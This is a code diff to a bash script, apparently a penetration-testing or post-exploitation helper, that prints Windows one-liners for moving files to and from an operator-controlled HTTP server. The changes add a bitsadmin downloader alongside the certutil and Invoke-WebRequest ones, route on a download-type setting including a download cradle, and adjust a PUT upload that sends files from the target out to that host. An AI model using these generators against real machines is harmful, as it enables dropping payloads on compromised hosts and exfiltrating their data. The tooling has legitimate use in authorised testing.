@@ -14,11 +14,17 @@ escape_sed() {
 }
 
 generate_windows_download() {
-    if [[ ! -z "$current_shell_type" ]]; then
-        if [[ "$current_shell_type" == "powershell" ]]; then
+    if [[ ! -z "$windows_download_type" ]]; then
+        if [[ "$windows_download_type" == "powershell" ]]; then
             generate_iwr "$1" "$2"
-        else
+        elif [[ "$windows_download_type" == "cmd" ]]; then
             generate_certutil "$1" "$2"
+        elif [[ "$windows_download_type" == "bitsadmin" ]]; then
+            generate_bitsadmin "$1" "$2"
+        elif [[ "$windows_download_type" == "cradle" ]]; then
+            generate_iwr_cradle "$1"
+        else
+            echo "Unsupported shell type: $windows_download_type"
         fi
     else
         generate_iwr "$1" "$2"
@@ -38,6 +44,23 @@ generate_certutil() {
     echo "(certutil -urlcache -f http://$http_ip:$http_port/$file $outfile);"
 }
 
+generate_bitsadmin() {
+    local file=$1
+    local outfile=$2
+    if [[ -z $outfile ]]; then
+        outfile=$file
+    fi
+    if [[ -z $temp_dir ]]; then
+        temp_dir="C:\\Windows\\Temp"
+    fi
+    outfile="$temp_dir\\$outfile"
+    if [ -z "$http_ip" ] || [ -z "$http_port" ]; then
+        echo "HTTP IP address and port must be set before running bitsadmin."
+        return 1
+    fi    
+    echo "(bitsadmin /Transfer myJob http://$http_ip:$http_port/$file $outfile);"
+}
+
 generate_iwr() { 
     local file=$1
     local outfile=$2
@@ -52,7 +75,7 @@ generate_iwr() {
         echo "iwr -uri http://$http_ip:$http_port/$file -OutFile $outfile;"
         return 0
     fi
-    echo "if (-not (Test-Path $outfile)) { iwr -uri http://$http_ip:$http_port/$file -OutFile $outfile; };"
+    echo "if (-not (Test-Path $outfile)) { iwr -uri http://$http_ip:$http_port/$file -OutFile $outfile -UseBasicParsing; };"
 }
 
 generate_iwr_cradle() {
@@ -74,7 +97,7 @@ upload_file() {
         echo "File must be specified for upload."
         return 1
     fi
-    echo "iwr -Uri http://$http_ip:$http_port/$file -InFile \"$infile\" -Method Put ;"
+    echo "iwr -Uri http://$http_ip:$http_port/$file -InFile \"$infile\" -Method Put -UseBasicParsing ;"
 }
 
 upload_file_windows() {
